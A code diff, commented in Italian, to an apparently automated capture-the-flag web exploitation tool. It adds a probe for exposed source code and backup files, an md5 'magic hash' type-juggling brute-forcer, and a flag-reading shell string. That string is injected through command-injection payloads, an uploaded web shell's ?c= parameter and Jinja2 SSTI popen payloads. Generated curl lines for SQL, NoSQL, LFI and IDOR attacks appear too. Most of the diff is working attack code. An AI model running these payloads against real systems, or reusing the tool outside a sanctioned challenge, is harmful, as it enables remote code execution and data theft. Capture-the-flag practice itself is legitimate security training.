@@ -679,10 +679,116 @@ def attack_lfi(start, inv, got):
     return got
 
 
+SRC_FOUND = {}   # {url: sorgente ripulito} letto LIVE da endpoint che espongono il codice
+_SRC_LINK = re.compile(r'(?i)(show_?source|view[-_]?source|sorgent|\.phps\b|[?&]s\b|[?&]source\b|[?&]code\b|[?&]debug\b)')
+_LOOKS_SRC = re.compile(r'(?i)(<\?php|&lt;\?php|highlight_file|\bdef\s+\w+\(|\bfunction\s+\w+\s*\(|require(?:_once)?\s*\(|include(?:_once)?\s*\(|app\.(?:get|post)\(|SELECT\s.+\sFROM|\$_(?:GET|POST|REQUEST|COOKIE)\[)')
+
+
+def _magic_md5(n, cap=8_000_000):
+    """X con X == substr(md5(X),0,n) in PHP loose '==': entrambi '0e'+cifre valgono 0.
+    ponytail: brute diretto (atteso ~3M prove per n=24), tetto cap; alza cap se n grande."""
+    for i in range(cap):
+        x = "0e" + str(i)
+        h = hashlib.md5(x.encode()).hexdigest()[:n]
+        if h[:2] == "0e" and h[2:].isdigit():       # md5 troncato = '0e'+cifre -> == 0
+            return x
+    return None
+
+
+def _magic_try(start, txt, grab, got):
+    """Se il sorgente confronta input == substr(md5(input),0,N) con '==' (type juggling),
+    trova il punto fisso magic-hash e lo invia al parametro giusto. Generale.
+    Normalizza prima gli spazi (highlight_file ne mette tra ogni token: 'md5 ( ... )')."""
+    t = re.sub(r'\s+', ' ', txt)                     # nbsp/spazi -> singolo spazio
+    t = re.sub(r'\s*([()\[\],;])\s*', r'\1', t)      # togli spazi attorno a ()[],;
+    if not re.search(r'(?i)==\s*(?:substr\()?md5\(', t):
+        return got
+    mn = re.search(r'(?i)md5\([^)]*\),0,(\d+)', t)
+    cmp_var = re.search(r'(?i)(\$\w+)\s*==\s*(?:substr\()?md5\(', t)
+    param = meth = None
+    if cmp_var:                                       # lega la var confrontata al suo $_GET/POST
+        a = re.search(r'(?i)\%s\s*=\s*\$_(GET|POST|REQUEST)\[[\'"](\w+)[\'"]\]'
+                      % re.escape(cmp_var.group(1)), t)
+        if a:
+            meth, param = a.group(1).upper(), a.group(2)
+    if not param:                                     # fallback: ultimo $_GET/POST non-toggle
+        ps = re.findall(r'(?i)\$_(GET|POST|REQUEST)\[[\'"](\w+)[\'"]\]', t)
+        if not ps:
+            return got
+        meth, param = ps[-1][0].upper(), ps[-1][1]
+    n = int(mn.group(1)) if mn else 32
+    x = _magic_md5(n)
+    if not x:
+        return got
+    base = start.split("?")[0]
+    if meth == "POST":
+        _, _, bb, _ = http(base, data={param: x}, note=f"magic-hash {param}={x}")
+    else:
+        _, _, bb, _ = http(base + "?" + urllib.parse.urlencode({param: x}),
+                           note=f"magic-hash {param}={x}")
+    grab(bb or "", "magic hash (loose ==)")
+    return got
+
+
+def attack_source(start, pages, got):
+    """Segue gli endpoint che ESPONGONO il sorgente (?s, ?source, ?show_source, .phps,
+    link 'sorgente'/'view source'), lo legge, ci cerca la flag e lo scansiona
+    (secret/SQLi/sink) per alimentare gli altri attacchi. Lecito: lettura statica."""
+    grab = _grab(got)
+    host = urllib.parse.urlsplit(start).netloc
+    cands = []
+    for p in pages:                                  # 1) link che puzzano di sorgente
+        for href in re.findall(r'(?:href|src|action)=["\']([^"\'#]+)["\']', p["body"], re.I):
+            if _SRC_LINK.search(href):
+                nu = urllib.parse.urljoin(p["url"], href)
+                if urllib.parse.urlsplit(nu).netloc == host:
+                    cands.append(nu)
+    paths = {urllib.parse.urlsplit(p["url"])._replace(query="", fragment="").geturl()
+             for p in pages} | {start.split("?")[0]}
+    for base in paths:                               # 2) sintetizzati su ogni path visto
+        for q in ("?source", "?s", "?show_source", "?showsource", "?view-source", "?code"):
+            cands.append(base + q)
+        if base.endswith(".php"):
+            cands.append(base + "s")                 # index.phps
+        for suf in ("~", ".bak", ".txt", ".save"):
+            cands.append(base + suf)
+    tried = set()
+    for u in dict.fromkeys(cands):
+        if len(tried) > 40:                          # ponytail: tetto, niente flood
+            break
+        tried.add(u)
+        st, hh, bb, _ = http(u, note="sorgente?", timeout=8)
+        if not bb or not _LOOKS_SRC.search(bb):
+            continue
+        txt = _strip_html(bb)
+        grab(bb, f"sorgente {u}")
+        grab(txt, f"sorgente {u}")
+        if got:
+            return got
+        SRC_FOUND[u] = txt
+        _scan_source({u: txt})                       # popola _SRC_SECRETS + rileva sink
+        if _magic_try(start, txt, grab, got):        # type-juggle md5 troncato
+            return got
+    return got
+
+
+def _strip_html(t):
+    return html.unescape(re.sub(r'<[^>]+>', ' ', t))
+
+
 _CMDI_FIELD = re.compile(r'(?i)(cmd|command|exec|cmdline|run|query|^q$|search|host|'
                          r'ip|ping|dns|addr|url|target|domain|shell|term)')
+# Lettura flag UNIVERSALE: file comuni + ESEGUIBILI getflag/readflag. Molte challenge
+# (OliCyber: Shells' Revenge 2, ...) NON mettono la flag in un file ma in un binario
+# /getflag da ESEGUIRE (spesso SUID). 'cat' da solo non la trova mai: va lanciato.
+_READ_FLAG = ("cat /flag* /flag.txt flag* ./flag* 2>/dev/null; "
+              "/getflag 2>/dev/null; /readflag 2>/dev/null; "
+              "getflag 2>/dev/null; readflag 2>/dev/null")
+
 _CMDI_PAYLOADS = [
     "cat /flag.txt", "cat /flag", "cat flag.txt",          # diretto
+    "/getflag", ";/getflag", "|/getflag", "$(/getflag)",   # flag = eseguibile, non file
+    "/readflag", ";/readflag", "|/readflag",
     ";cat /flag.txt", "|cat /flag.txt", "$(cat /flag.txt)",  # concatenazione shell
     "cat\t/flag.txt",                                      # TAB se lo spazio e' filtrato
     "cat\t/fl'a'g.txt",                                    # quote-removal se 'flag' e' filtrata
@@ -1855,8 +1961,8 @@ def attack_upload(start, inv, got):
                 continue
             rel = m.group(0).lstrip("/")
             url = urllib.parse.urljoin(base, rel)
-            c = "?c=" + urllib.parse.quote("cat /flag* flag* /flag.txt 2>/dev/null")
-            _, _, sb, _ = http(url + c, note="shell: cat /flag*")
+            c = "?c=" + urllib.parse.quote(_READ_FLAG)
+            _, _, sb, _ = http(url + c, note="shell: leggi/esegui flag")
             grab(sb or "", "upload -> RCE")
             if got:
                 return got
@@ -1931,9 +2037,9 @@ def attack_git(start, got):
 
 SSTI_PROBES = (("{{7*7}}", "{{7*8}}"), ("${7*7}", "${7*8}"), ("<%= 7*7 %>", "<%= 7*8 %>"))
 SSTI_RCE = ("{{config}}", "{{self}}",
-            "{{cycler.__init__.__globals__.os.popen('cat /flag* flag* /flag.txt').read()}}",
+            "{{cycler.__init__.__globals__.os.popen(%r).read()}}" % _READ_FLAG,
             "{{request.application.__globals__.__builtins__."
-            "__import__('os').popen('cat /flag*').read()}}")
+            "__import__('os').popen(%r).read()}}" % _READ_FLAG)
 
 
 def attack_ssti(start, inv, got):
@@ -2008,7 +2114,9 @@ def attack_idor(start, pages, got):
 def _auto_solve(start, inv, pages, got):
     """Lancia gli attacchi per tecnica sull'inventario, si ferma alla prima flag."""
     vprint("-- Attacchi automatici (per tecnica, su tutti gli input) --")
-    for name, fn in (("access control / elevazione", lambda: attack_elevate(start, inv, got)),
+    for name, fn in (("sorgente esposta (?s/?source/show_source/.phps): leggi + scansiona",
+                      lambda: attack_source(start, pages, got)),
+                     ("access control / elevazione", lambda: attack_elevate(start, inv, got)),
                      ("IDOR / enumerazione id (/api/note/<id>, /user/<id>, ...)",
                       lambda: attack_idor(start, pages, got)),
                      ("sessione firmata (Rack/Flask/Rails): cracca secret + forgia",
@@ -2111,10 +2219,11 @@ def http(url, data=None, method=None, headers=None, timeout=15, note=None):
         path = urllib.parse.urlsplit(url).path or "/"
         flag = next((f for f in FLAG_RE.findall(bb or "")), "")
         loc = hh.get("Location", "") if isinstance(hh, dict) else ""
-        sig = (m, path, st, len(bb or ""))
+        sig = (m, path, st)                   # dedup su metodo+path+stato: NON sulla lunghezza
+        # (la lunghezza varia a ogni prova -> altrimenti stampa centinaia di righe uguali)
         if flag:                              # la flag: sempre
             print(f"      -> [FLAG] {m} {path}   {flag}")
-        elif sig not in _LIVE_SEEN:           # risposta nuova (stato/dimensione mai visti): una volta
+        elif sig not in _LIVE_SEEN:           # endpoint/stato mai visto: una riga sola
             _LIVE_SEEN.add(sig)
             if st != 404:                     # i 404 (path inesistenti) restano solo nel TRACE
                 print(f"      -> {m} {path}  [{st}] {len(bb or '')}b"
@@ -2828,7 +2937,11 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
     """Costruisce le ALTERNATIVE (menu guidato) da cio' che e' stato trovato. Ogni
     voce porta passi COPIA-INCOLLA e, dove possibile, un "run" che ESEGUE la tecnica
     dal vivo contro il sito (il guidato prova davvero ad arrivare alla flag)."""
-    base = url if url.endswith("/") else url + "/"
+    # base = ORIGIN (schema://host/): i path (IDOR, robots, .git, metodi, spider) partono
+    # da qui. Usare l'URL grezzo appiccicava query/filename ai path -> comandi rotti tipo
+    # 'index.php?page=upload.php/api/note/0'.
+    _sp = urllib.parse.urlsplit(url)
+    base = f"{_sp.scheme}://{_sp.netloc}/"
     start, pages = url, pages or []
     alts = []
 
@@ -2862,7 +2975,7 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
 
     alts.append({"t": "IDOR / API: id enumerabili (/api/note/<id>, /user/<id>)",
         "term": [f"for i in $(seq 0 60); do curl -s '{base}api/note/'$i; done "
-                 "| grep -aoE 'flag\\{{[^}}]*\\}}'",
+                 "| grep -aoE 'flag\\{[^}]*\\}'",
                  f"prova anche:  {base}api/user/<id> , {base}note/<id> , {base}?id=<id>"],
         "py": ["import urllib.request as U",
                "for i in range(0, 80):",
@@ -3012,7 +3125,7 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
             f"./solver sqli '{bu}?{k}=1'                      (SQLi automatica sul parametro)",
             f"curl -s '{bu}?{k}=;id'                          (command injection)",
             f"curl -s '{bu}?{k}=-3'                           (indice negativo: Gabibbo's friend)",
-            f"curl -s '{bu}?{k}[\\$ne]='  o  '{bu}?{k}[\\$eq]=secret'   (NoSQL)",
+            f"curl -s '{bu}?{k}[$ne]='  o  '{bu}?{k}[$eq]=secret'   (NoSQL)",
             f"curl -s '{bu}?{k}=%7B%7B7*7%7D%7D'              (SSTI: se stampa 49)",
             "--- LFI / file disclosure ---",
             f"curl -s '{bu}?{k}=php://filter/convert.base64-encode/resource=index.php' "
@@ -4242,7 +4355,7 @@ _SRC_PATTERNS = [
     r'(?i)(execute\(|executemany\(|cursor\.|\bquery\(|SELECT\s+.+\s+FROM)')),
  ("SSTI (template)", 2, re.compile(
     r'(?i)(render_template_string|Template\(|env\.from_string|\{\{.{1,40}\}\})')),
- ("confronto debole / magic hash", 2, re.compile(r'(==\s*md5\(|md5\([^)]*\)\s*==|strcmp\()')),
+ ("confronto debole / magic hash", 2, re.compile(r'(==\s*(?:substr\(\s*)?md5\(|md5\([^)]*\)\s*==|strcmp\()')),
  ("rotta / endpoint", 3, re.compile(
     r'(?i)(@\w+\.(?:route|get|post|put|delete)\s*\(|app\.(?:get|post|put|delete|use)\s*\('
     r'|router\.(?:get|post|put|delete)\s*\(|Route::(?:get|post|put|delete)\s*\()')),
